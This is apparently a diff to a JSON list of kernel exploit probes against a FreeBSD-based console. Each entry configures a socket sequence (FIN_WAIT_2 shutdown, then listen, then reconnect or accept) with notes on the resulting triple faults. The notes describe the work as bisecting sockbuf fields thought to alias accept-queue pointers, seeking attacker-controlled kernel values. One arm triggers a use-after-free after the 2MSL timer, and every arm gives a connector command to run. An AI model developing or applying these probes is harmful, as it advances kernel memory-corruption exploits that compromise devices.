+   "note": "Control sweep 1 for the same-port reconnect crash (P121: completing a connection on the converted listener triple-faults the kernel, 2/2). After listen(8,1) the child sets SO_RCVTIMEO=3600s on fd 8. If sb_timeo aliases sol_qlimit in the union, this raises the queue limit the incoming connection is checked against, and the connection may stay queued instead of being dropped/torn down - a surviving run would let accept() return it. UDP tag 0x10b = setsockopt return (want 0). Connector: python tools\\tcp_connector.py <console-ip> 33877 8192 1800 1800 0 1 8 40000. Outcome to compare with P121: console down again = no effect; console up with CONNECT2 ok = the lever changed the path."
+  },
+  {
+   "name": "P123_finwait2_rcvlowat0",
+   "rank": 192,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33879,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "rcvlowat": 0
+   },
+   "note": "Control sweep 2. P122 showed SO_RCVTIMEO (candidate alias of sol_qlimit) does not change the same-port reconnect crash. This arm sets SO_RCVLOWAT=0 on fd 8 after the conversion - the candidate alias of sol_qlen. If the crash is the queue-overflow check during sonewconn insert (qlen+1 > qlimit), qlen starting at 0 instead of the default 1 changes the arithmetic and may let the connection stay queued (console survives, CONNECT2 ok). UDP tag 0x10c = setsockopt return. Connector: python tools\\tcp_connector.py <console-ip> 33879 8192 1800 1800 0 1 8 40000. Console down again = the crash does not depend on qlen either (points at the TAILQ pointer write itself)."
+  },
+  {
+   "name": "P124_finwait2_rcvlowat_pre",
+   "rank": 193,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33881,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "rcvlowat_pre": 0
+   },
+   "note": "Control sweep 2b. P123 set SO_RCVLOWAT after the conversion but setsockopt returned -1, so the lever never applied. This arm sets it right after accept, while fd 8 is still a normal connected socket (UDP tag 0x10d = return, want 0), so the value is in the sockbuf before listen() recycles it. If sol_qlen aliases sb_lowat and the queue-overflow check during the sonewconn insert is the crash trigger, a zero qlen changes the arithmetic and the console may survive with CONNECT2 ok. Connector: python tools\\tcp_connector.py <console-ip> 33881 8192 1800 1800 0 1 8 40000. Console down again = the crash does not depend on the front sockbuf fields either."
+  },
+  {
+   "name": "P125_finwait2_peek_accept",
+   "rank": 194,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33883,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "after": "peekaccept"
+   },
+   "note": "Alias-confirmation arm. From the FreeBSD source layout, sol_comp.tqh_first (+0x58) sits over sb_ccc (claimed chars): a normal read returns it to 0, which matches every accept so far returning -1 without touching the queue. MSG_PEEK leaves the data claimed, so sb_ccc stays = peeked length. Child A: SHUT_WR, 0.3s, SHUT_WR, listen(8,1)=0, recvfrom(8, 16 bytes, MSG_PEEK), accept(8). If the alias is real, accept reads tqh_first=16 and dereferences 16+0x60 -> kernel page fault at a small address = a PRINTABLE panic naming accept1, i.e. the first readable crash and a value we control. UDP tags: 0x105 listen, 0x108 peek, 0x10a accept. Connector: python tools\\tcp_connector.py <console-ip> 33883 8192 1800 1800 0 1. If accept returns -1 again, sb_ccc is not the queue head and the alias is elsewhere."
+  },
+  {
+   "name": "P126_finwait2_sameport_nodata",
+   "rank": 195,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33885,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "race2": true,
+    "accept_at": 10
+   },
+   "note": "Crash-source discriminator for the same-port reconnect triple fault (P121, 3/3). Identical arm, but the PC connector sends ZERO bytes: so_rcv is empty at conversion (sb_mb NULL, sb_cc 0). If the console still goes down after CONNECT2 ok, the corrupted pointer is a sockbuf field with a non-zero default value, not the mbuf chain; if it survives, the queued mbufs (sb_mb/sb_cc) are the source of the bad queue pointer and the next arm should vary the queued byte count. Connector: python tools\\tcp_connector.py <console-ip> 33885 0 1800 1800 0 1 8 40000."
+  },
+  {
+   "name": "P127_finwait2_rcvbuf_pre",
+   "rank": 196,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33887,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "race2": true,
+    "accept_at": 10,
+    "rcvbuf_pre": 4096
+   },
+   "note": "Control sweep 3. SO_RCVBUF=4096 set on fd 8 before the conversion (the kernel accepts this one, unlike SO_RCVLOWAT). It writes the sockbuf hiwat/mbmax fields; if either aliases the accept-queue head or tail pointer, the same-port reconnect crash changes character (different panic, printable fault at a value near 4096, or survival). UDP tag 0x10e = setsockopt return. Connector: python tools\\tcp_connector.py <console-ip> 33887 8192 1800 1800 0 1 8 40000. Console down again = neither hiwat nor mbmax is the corrupted pointer."
+  },
+  {
+   "name": "P128_finwait2_rcvbuf64k",
+   "rank": 197,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33889,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "race2": true,
+    "accept_at": 10,
+    "rcvbuf_pre": 65536
+   },
+   "note": "RCVBUF sweep point 2, with readback. P127 (RCVBUF=4096) survived 2/2 while the default crashed 5/5. This arm sets SO_RCVBUF=65536, then reads it back via getsockopt (UDP tag 0x10f = the kernel clamp result; tag 0x10e = setsockopt return). If this crashes again, the field the buffer size aliases has a threshold between the two values; if it survives, the whole range up to the default steers the abort path. Connector: python tools\\tcp_connector.py <console-ip> 33889 8192 1800 1800 0 1 8 40006."
+  },
+  {
+   "name": "P129_finwait2_rcvbuf32k",
+   "rank": 198,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33891,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "race2": true,
+    "accept_at": 10,
+    "rcvbuf_pre": 32768
+   },
+   "note": "RCVBUF bisect midpoint. Known: 4096 survives 2/2 (peer RST, no insert), 65536 crashes. This run sets 32768 and reads it back (UDP 0x10f). Console down => flip point is between 4096 and 32768; console up => between 32768 and 65536. Connector: python tools\\tcp_connector.py <console-ip> 33891 8192 1800 1800 0 1 8 40008."
+  },
+  {
+   "name": "P130_finwait2_rcvbuf4k_nodata",
+   "rank": 199,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33893,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "race2": true,
+    "accept_at": 10,
+    "rcvbuf_pre": 4096
+   },
+   "note": "Discriminator for the RCVBUF threshold. RCVBUF=4096 survived twice with 8KB queued, while 32768/65536 crashed and default crashed even with 0 bytes (P126). With RCVBUF=4096 and 0 bytes sent: survive => the buffer value alone steers the abort path; crash => the 4096 survival depended on how much data was queued (window/queue fill), not the field. Connector: python tools\\tcp_connector.py <console-ip> 33893 0 1800 1800 0 1 8 40010."
+  },
+  {
+   "name": "P131_finwait2_rcvbuf4k_1kdata",
+   "rank": 200,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33895,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "race2": true,
+    "accept_at": 10,
+    "rcvbuf_pre": 4096
+   },
+   "note": "Queue-fill sweep at RCVBUF=4096. P127 (8KB sent, ~4KB queued + ~4KB in flight) survived 2/2; P130 (0 bytes) crashed. This run sends 1024 bytes - fully queued inside the 4KB window, nothing in flight. Survive => the queued byte count (a data-side counter aliasing a queue field) is the variable; crash => the 8KB survival depended on data still in flight / pending ACK state, not the queue contents. Connector: python tools\\tcp_connector.py <console-ip> 33895 1024 1800 1800 0 1 8 40012."
+  },
+  {
+   "name": "P132_finwait2_rcvbuf4k_64kdata",
+   "rank": 201,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 8,
+   "hangs": 3,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33897,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "race2": true,
+    "accept_at": 10,
+    "rcvbuf_pre": 4096
+   },
+   "note": "Discriminator: RCVBUF=4096 with 64KB sent (vs 8KB = survive 2/2, 1KB = crash, 0B = crash). If this survives, the rule is \"data exceeds buffer so part stays in flight at shutdown\"; if it crashes, the 8KB shape was special. Connector: python tools\\tcp_connector.py <console-ip> 33897 65536 1800 1800 0 1 8 40014."
+  },
+  {
+   "name": "P133_finwait2_survive_accept",
+   "rank": 202,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 40,
+   "hangs": 8,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33899,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "race2": true,
+    "accept_at": 10,
+    "rcvbuf_pre": 4096,
+    "after": "accept",
+    "nonblock": true
+   },
+   "note": "The surviving shape (RCVBUF=4096 + 8KB sent, where the same-port reconnect aborts the new connection instead of crashing the kernel) with accept(8) added after the conversion: fcntl F_GETFL, then accept. If the aborted connection left the queue observable, accept returns an fd or a different error; a TAILQ panic would be the aliasing artifact. UDP tags: 0x10e setsockopt, 0x10f readback, 0x101 SHUT_WR, 0x103 SHUT_WR2, 0x105 listen, 0x109 fcntl, 0x108 accept. Connector: python tools\\tcp_connector.py <console-ip> 33899 8192 1800 1800 0 1 8 40016."
+  },
+  {
+   "name": "P134_finwait2_bigbacklog_insert",
+   "rank": 203,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 40,
+   "hangs": 8,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33903,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "race2": true,
+    "accept_at": 10,
+    "rcvbuf_pre": 4096,
+    "after": "accept",
+    "nonblock": true,
+    "backlog": 4096
+   },
+   "note": "Insert-path arm. The sonewconn abort fires only when qlen+incqlen > qlimit; with listen(8, 4096) qlimit is huge, so the same-port reconnect that previously aborted now performs the TAILQ_INSERT_TAIL through sol_comp.tqh_last (aliased sockbuf field). With RCVBUF=4096 steering the sockbuf side, the insert's write target changes - a printable fault (ud2 / page fault) here would finally reveal the tqh_last value, vs the silent triple fault at default. Accept follows non-blocking to read the queue state. Connector: python tools\\tcp_connector.py <console-ip> 33903 8192 1800 1800 0 1 8 40018."
+  },
+  {
+   "name": "P135_finwait2_2msl_uaf_accept",
+   "rank": 204,
+   "probe": "tcp_accept_shutdown_listen",
+   "retries": 40,
+   "hangs": 8,
+   "timeout": 240,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "port": 33907,
+    "uport": 33901,
+    "stage": "finwait2child",
+    "settle": 0.3,
+    "wait": 0,
+    "disconnect": "wr",
+    "accept_at": 90,
+    "after": "accept",
+    "nonblock": true
+   },
+   "note": "2MSL UAF arm: convert the socket (FIN_WAIT_2 -> SHUT_WR/SHUT_RDWR -> listen), then park past the ~60s TT_2MSL timer that was armed at conversion, then touch fd 8 with a non-blocking accept at t=90s. If the timer freed the old tcpcb/inp, accept1 operates on freed kernel memory (UAF); a returned fd, a panic, or a bogus error is the signal. Telemetry tags: 0x101 SHUT_WR, 0x103 SHUT_WR2, 0x105 listen, 0x109 fcntl, 0x108 accept. Connector: python tools\\\\tcp_connector.py <console-ip> 33907 8192 1800 1800 0 1"
+  },
+  {
+   "name": "P136_unix_shutdown_listen",
+   "rank": 205,
+   "probe": "unix_shutdown_listen",
+   "retries": 20,
+   "hangs": 4,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {
+    "steps": 7,
+    "noclose": true
+   },
+   "note": "Markers reached tag=9 (close(5) returned, close(8) next) and the page hung with the console UP; an earlier run went console-DOWN. noclose removes both closes: if the page still hangs, the hang is the harness return path, not socket teardown."
+  },
+  {
+   "name": "P137_noop_control",
+   "rank": 206,
+   "probe": "noop",
+   "retries": 20,
+   "hangs": 4,
+   "timeout": 60,
+   "skip": "namedobj,reclaim,ipv6,pipe,sockpair,mmap,sysctl,thr_self,aio_init,notify,ipmi",
+   "spec": {},
+   "note": "Control: no extra calls. If this cannot pivot, the bench/calibration is the problem, not the probe."
+  }
+ ]
+}
